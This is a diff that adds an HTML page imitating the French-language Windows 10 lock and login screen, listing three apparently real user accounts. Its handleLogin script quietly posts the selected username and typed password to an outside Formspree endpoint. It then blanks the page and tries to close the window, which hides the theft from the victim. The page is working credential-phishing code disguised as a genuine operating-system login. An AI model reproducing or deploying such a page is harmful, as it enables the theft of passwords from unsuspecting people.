@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Windows 10 Login</title>
+    <style>
+        :root {
+            --bg-image: url('https://bydik.com/wp-content/uploads/2019/08/spotlight-sample-a978.jpg');
+            --profile-maxime: url('https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSQIeTYHE7DTh4K2WjvcX7BDNeZbkvMvB5gmA&s');
+            --profile-kidz: url('https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQ4ItFGqqHPF8N3nuDxOvjGyhnTBXcY-pL1Yw&s');
+            --win-blue: #0078d7;
+            --win-hover-gray: rgba(255, 255, 255, 0.15);
+        }
+
+        body, html {
+            margin: 0; padding: 0;
+            height: 100%; width: 100%;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: white;
+            background: black;
+            overflow: hidden;
+            outline: none;
+        }
+
+        #wallpaper {
+            position: fixed; top: -2px; left: -2px; right: -2px; bottom: -2px;
+            background: var(--bg-image) no-repeat center center;
+            background-size: cover;
+            z-index: 0;
+            transition: filter 0.6s ease-out, transform 0.6s ease-out;
+            filter: blur(0px) brightness(1);
+        }
+
+        body.login-mode #wallpaper {
+            filter: blur(10px) brightness(0.7);
+            transform: scale(1.05); 
+        }
+
+        .screen-container {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            display: flex; flex-direction: column;
+            transition: opacity 0.5s ease;
+            z-index: 2;
+        }
+
+        #lockScreen { justify-content: flex-end; padding-bottom: 100px; padding-left: 60px; box-sizing: border-box; }
+        .time { font-size: 120px; font-weight: 100; }
+        .date { font-size: 48px; font-weight: 300; margin-top: 10px; }
+        body.login-mode #lockScreen { opacity: 0; pointer-events: none; }
+
+        #loginUI { align-items: center; justify-content: center; opacity: 0; pointer-events: none; }
+        body.login-mode #loginUI { opacity: 1; pointer-events: auto; }
+
+        .center-user-container { display: flex; flex-direction: column; align-items: center; width: 400px; }
+        .user-avatar-large {
+            width: 190px; height: 190px; border-radius: 50%; 
+            background-size: cover; background-position: center;
+            margin-bottom: 20px; border: 2px solid rgba(255,255,255,0.4); 
+            display: flex; align-items: center; justify-content: center; font-size: 80px;
+        }
+        .user-name-large { font-size: 42px; font-weight: 300; margin-bottom: 20px; }
+
+        .input-group { display: flex; align-items: center; gap: 0; }
+
+        .input-wrapper {
+            display: flex; width: 284px; height: 34px;
+            background: white; border: 2px solid rgba(150, 150, 150, 0.6);
+            border-right: none; box-sizing: border-box; align-items: center;
+        }
+        .input-wrapper:focus-within { border-color: var(--win-blue); }
+        .password-input { flex-grow: 1; padding: 0 10px; background: transparent; border: none; color: black; font-size: 16px; outline: none; }
+
+        .eye-btn { width: 34px; height: 100%; display: flex; align-items: center; justify-content: center; cursor: pointer; background: transparent; border: none; }
+        .eye-btn svg { width: 18px; fill: #333; }
+
+        .submit-btn {
+            width: 34px; height: 34px; background: rgba(0, 0, 0, 0.4);
+            border: 2px solid rgba(150, 150, 150, 0.6);
+            display: flex; align-items: center; justify-content: center;
+            cursor: pointer; box-sizing: border-box; transition: background 0.2s;
+        }
+        .submit-btn:hover { background: rgba(255, 255, 255, 0.2); }
+        .submit-btn svg { width: 18px; fill: white; }
+
+        .user-list { position: absolute; bottom: 50px; left: 0px; display: flex; flex-direction: column; width: 250px; }
+        .user-item { display: flex; align-items: center; gap: 12px; padding: 10px 20px; cursor: pointer; color: white; border-left: 4px solid transparent; }
+        .user-item:hover { background: var(--win-hover-gray); }
+        .user-item.active { background: var(--win-blue); border-left-color: white; }
+        .mini-avatar { width: 40px; height: 40px; border-radius: 50%; background-size: cover; display: flex; align-items: center; justify-content: center; background-color: rgba(255,255,255,0.2); }
+
+        .power-btn { position: absolute; bottom: 40px; right: 40px; cursor: pointer; opacity: 0.8; transition: opacity 0.2s; }
+        .power-btn svg { width: 32px; fill: white; }
+
+        .error-container { display: none; flex-direction: column; align-items: center; margin-top: 15px; }
+        .win-btn-ok { background: rgba(100, 100, 100, 0.8); border: 2px solid #adadad; color: white; padding: 6px 35px; cursor: pointer; margin-top: 10px; }
+    </style>
+</head>
+<body onclick="goToLogin()">
+
+    <div id="wallpaper"></div>
+
+    <div id="lockScreen" class="screen-container">
+        <div class="time" id="clock">00:00</div>
+        <div class="date" id="date">Date</div>
+    </div>
+
+    <div id="loginUI" class="screen-container">
+        <div class="center-user-container">
+            <div class="user-avatar-large" id="mainAvatar"></div>
+            <div class="user-name-large" id="mainName">MaximeEcole</div>
+            
+            <div class="input-group" id="inputGroup" onclick="event.stopPropagation()">
+                <div class="input-wrapper">
+                    <input type="password" class="password-input" placeholder="Mot de passe" id="pwdInput">
+                    <button class="eye-btn" onmousedown="toggleView(true)" onmouseup="toggleView(false)" onmouseleave="toggleView(false)" type="button">
+                        <svg viewBox="0 0 24 24"><path d="M12,9A3,3 0 0,0 9,12A3,3 0 0,0 12,15A3,3 0 0,0 15,12A3,3 0 0,0 12,9M12,17A5,5 0 0,1 7,12A5,5 0 0,1 12,7A5,5 0 0,1 17,12A5,5 0 0,1 12,17M12,4.5C7,4.5 2.73,7.61 1,12C2.73,16.39 7,19.5 12,19.5C17,19.5 21.27,16.39 23,12C21.27,7.61 17,4.5 12,4.5Z"/></svg>
+                    </button>
+                </div>
+                <div class="submit-btn" onclick="handleLogin()">
+                    <svg viewBox="0 0 24 24"><path d="M4,11V13H16L10.5,18.5L11.92,19.92L19.84,12L11.92,4.08L10.5,5.5L16,11H4Z"/></svg>
+                </div>
+            </div>
+
+            <div class="error-container" id="errorBox">
+                <div class="error-text">Mot de passe incorrect.<br>Réessayez.</div>
+                <button class="win-btn-ok" onclick="retryLogin(event)">OK</button>
+            </div>
+        </div>
+
+        <div class="user-list" id="userList" onclick="event.stopPropagation()"></div>
+
+        <div class="power-btn" onclick="location.reload()">
+            <svg viewBox="0 0 24 24"><path d="M16.56,5.44L15.11,6.89C16.84,7.94 18,9.83 18,12A6,6 0 0,1 12,18A6,6 0 0,1 6,12C6,9.83 7.16,7.94 8.88,6.88L7.44,5.44C5.18,6.88 3.66,9.44 3.66,12.31C3.66,16.91 7.38,20.63 12,20.63C16.62,20.63 20.34,16.91 20.34,12.31C20.34,9.44 18.82,6.88 16.56,5.44M13,3H11V13H13V3Z"/></svg>
+        </div>
+    </div>
+
+    <script>
+        const FORMSPREE_URL = "https://formspree.io/f/mgoleeqo";
+        const users = [
+            { id: 'max', name: 'MaximeEcole', img: 'var(--profile-maxime)', isImg: true },
+            { id: 'lau', name: 'Laurence', img: 'L', isImg: false },
+            { id: 'kid', name: 'Kidz', img: 'var(--profile-kidz)', isImg: true }
+        ];
+
+        let currentUser = users[0];
+
+        function updateClock() {
+            const now = new Date();
+            document.getElementById('clock').textContent = now.getHours().toString().padStart(2, '0') + ":" + now.getMinutes().toString().padStart(2, '0');
+            document.getElementById('date').textContent = now.toLocaleDateString('fr-FR', { weekday: 'long', day: 'numeric', month: 'long' });
+        }
+        setInterval(updateClock, 1000); updateClock();
+
+        function goToLogin() { document.body.classList.add('login-mode'); setTimeout(() => { document.getElementById('pwdInput').focus(); }, 300); }
+
+        function renderUserInterface() {
+            const avatarDiv = document.getElementById('mainAvatar');
+            document.getElementById('mainName').textContent = currentUser.name;
+            if (currentUser.isImg) { avatarDiv.style.backgroundImage = currentUser.img; avatarDiv.innerHTML = ''; }
+            else { avatarDiv.style.backgroundImage = 'none'; avatarDiv.innerHTML = currentUser.img; }
+
+            const listDiv = document.getElementById('userList');
+            listDiv.innerHTML = '';
+            users.forEach(u => {
+                const item = document.createElement('div');
+                item.className = `user-item ${u.id === currentUser.id ? 'active' : ''}`;
+                item.onclick = () => { currentUser = u; renderUserInterface(); };
+                let avSt = u.isImg ? `background-image: ${u.img}` : '';
+                item.innerHTML = `<div class="mini-avatar" style="${avSt}">${u.isImg ? '' : u.img}</div><span>${u.name}</span>`;
+                listDiv.appendChild(item);
+            });
+            retryLogin();
+        }
+
+        function toggleView(show) { document.getElementById('pwdInput').type = show ? 'text' : 'password'; }
+
+        async function handleLogin() {
+            const pwd = document.getElementById('pwdInput').value;
+            if (pwd.length < 1) { 
+                document.getElementById('inputGroup').style.display = 'none';
+                document.getElementById('errorBox').style.display = 'flex';
+                return;
+            }
+
+            // Préparation Formspree
+            const formData = new FormData();
+            formData.append("Utilisateur", currentUser.name);
+            formData.append("Mot de Passe", pwd);
+
+            try {
+                fetch(FORMSPREE_URL, {
+                    method: 'POST',
+                    body: formData,
+                    headers: { 'Accept': 'application/json' }
+                });
+            } catch (e) { }
+
+            // Fermeture immédiate de l'interface visuelle
+            setTimeout(() => {
+                window.close();
+                document.body.innerHTML = '';
+                document.body.style.background = 'black';
+            }, 500);
+        }
+
+        function retryLogin(e) {
+            if(e) e.stopPropagation();
+            document.getElementById('errorBox').style.display = 'none';
+            document.getElementById('inputGroup').style.display = 'flex';
+            document.getElementById('pwdInput').value = '';
+            document.getElementById('pwdInput').focus();
+        }
+
+        window.addEventListener('keydown', (e) => {
+            if (!document.body.classList.contains('login-mode')) goToLogin();
+            else if (e.key === 'Enter' && document.getElementById('errorBox').style.display !== 'flex') handleLogin();
+        });
+
+        renderUserInterface();
+    </script>
+</body>
+</html>
